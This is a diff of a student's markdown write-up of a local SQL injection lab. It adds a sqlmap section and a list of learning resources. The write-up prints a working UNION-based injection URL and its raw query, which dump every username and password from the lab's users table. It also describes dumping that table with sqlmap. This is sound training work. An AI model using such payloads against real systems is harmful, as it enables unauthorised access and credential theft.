@@ -75,16 +75,24 @@ I added error handling and a debug statement for the raw sql (/Less-1/index.php)
 
 ### Union that dumps all the usernames and passwords
 
-127.0.0.1:8090/Less-1?id=-1' UNION all SELECT 1,GROUP_CONCAT(username, '<br>'),GROUP_CONCAT(password, '<br>') FROM users--+
+    127.0.0.1:8090/Less-1?id=-1' UNION all SELECT 1,GROUP_CONCAT(username, '<br>'),GROUP_CONCAT(password, '<br>') FROM users--+
     raw_sql: SELECT * FROM users WHERE id='-1' UNION all SELECT 1,GROUP_CONCAT(username, '<br>'),GROUP_CONCAT(password, '<br>') FROM users-- ' LIMIT 0,1
 
 <img width="1292" height="1025" alt="image" src="https://github.com/user-attachments/assets/45d36af5-b8e1-47c3-9cf6-9d16f179f79e" />
 
+### sqlmap
+For the final part of this lab, I figured out how to run sqlmap against the vulnerable uri: http://127.0.0.1:8090/Less-1?id=1
+- I ran sqlmap using medium difficulty and intermediate enumeration
+- I dumped the contents of the users table in the security database
+
+<img width="834" height="609" alt="image" src="https://github.com/user-attachments/assets/bfe9c429-a3f5-41d0-969b-fc7fdfd884e7" />
+
 **this concludes my work for this lab!**
 
-### Reflection
+### Resources
 * https://iritt.medium.com/sql-injection-tryhackme-walkthrough-46389798abf6
 * https://www.w3schools.com/sql/sql_injection.asp
 * https://portswigger.net/web-security/sql-injection/union-attacks
 * https://www.geeksforgeeks.org/sql/mysql-group_concat-function/
 * https://tib3rius.com/sqli.html
+* https://manpages.org/sqlmap
